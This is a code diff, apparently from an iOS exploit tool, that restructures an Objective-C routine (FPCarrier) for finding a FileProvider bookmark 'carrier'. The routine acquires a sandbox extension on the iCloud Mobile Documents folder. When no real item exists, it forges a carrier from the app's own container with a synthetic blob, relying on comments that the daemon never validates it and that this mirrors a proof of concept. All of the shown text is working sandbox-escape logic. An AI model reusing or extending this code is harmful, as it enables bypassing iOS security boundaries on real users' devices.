@@ -734,41 +734,52 @@ static BOOL FPCarrier(NSData **outBookmark, NSString **outBlob, NSString **outDo
     static NSString *domain = nil;
     static dispatch_once_t once;
     dispatch_once(&once, ^{
+        // Locals first: an out-parameter cannot write back into a static.
+        NSData *foundBookmark = nil;
+        NSString *foundBlob = nil;
+        NSString *foundDomain = nil;
         NSString *documents = NSSearchPathForDirectoriesInDomains(
             NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-        if (documents.length &&
-            FPCarrierFrom(documents, @"own Documents", &carrier, &blob, &domain)) {
-            return;
-        }
-
         NSString *cloudDocs = @"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs";
-        if (FPCarrierFrom(cloudDocs, @"iCloud Drive", &carrier, &blob, &domain)) return;
 
-        // Some builds hide the iCloud path until the process holds an
-        // extension for the parent folder.
-        hd_bookmark_grant(@"/private/var/mobile/Library/Mobile Documents");
-        if (FPCarrierFrom(cloudDocs, @"iCloud Drive (parent granted)",
-                          &carrier, &blob, &domain)) {
-            return;
+        if (!(documents.length &&
+              FPCarrierFrom(documents, @"own Documents",
+                            &foundBookmark, &foundBlob, &foundDomain))) {
+            if (!FPCarrierFrom(cloudDocs, @"iCloud Drive",
+                               &foundBookmark, &foundBlob, &foundDomain)) {
+                // Some builds hide the iCloud path until the process holds an
+                // extension for the parent folder.
+                hd_bookmark_grant(@"/private/var/mobile/Library/Mobile Documents");
+                if (!FPCarrierFrom(cloudDocs, @"iCloud Drive (parent granted)",
+                                   &foundBookmark, &foundBlob, &foundDomain)) {
+                    // No FileProvider item anywhere: the app's own container works
+                    // as the carrier and the daemon never validates the blob
+                    // (hotd0g README), so a synthetic one is enough. Mirrors the
+                    // poc's PrepareCarrier fallback.
+                    NSError *ownError = nil;
+                    NSData *own = [[NSURL fileURLWithPath:NSHomeDirectory()]
+                        bookmarkDataWithOptions:0
+                        includingResourceValuesForKeys:nil
+                        relativeToURL:nil
+                        error:&ownError];
+                    if (own.length) {
+                        foundBookmark = own;
+                        foundBlob = @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
+                        foundDomain = @"";
+                        L(@"carrier: own container bookmark (%lu bytes, synthetic blob)",
+                          (unsigned long)own.length);
+                    } else {
+                        L(@"carrier: no usable file-provider identifier (%@)",
+                          ownError ?: @"missing key 0x2070");
+                    }
+                }
+            }
         }
 
-        // No FileProvider item anywhere: the app's own container works as the
-        // carrier and the daemon never validates the blob (hotd0g README), so a
-        // synthetic one is enough. Mirrors the poc's PrepareCarrier fallback.
-        NSError *ownError = nil;
-        NSData *own = [[NSURL fileURLWithPath:NSHomeDirectory()]
-            bookmarkDataWithOptions:0
-            includingResourceValuesForKeys:nil
-            relativeToURL:nil
-            error:&ownError];
-        if (own.length) {
-            carrier = own;
-            blob = @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
-            domain = @"";
-            L(@"carrier: own container bookmark (%lu bytes, synthetic blob)",
-              (unsigned long)own.length);
-        } else {
-            L(@"carrier: no usable file-provider identifier (%@)", ownError ?: @"missing key 0x2070");
+        if (foundBlob.length) {
+            carrier = foundBookmark;
+            blob = foundBlob;
+            domain = foundDomain ?: @"";
         }
     });
     if (!carrier) return NO;
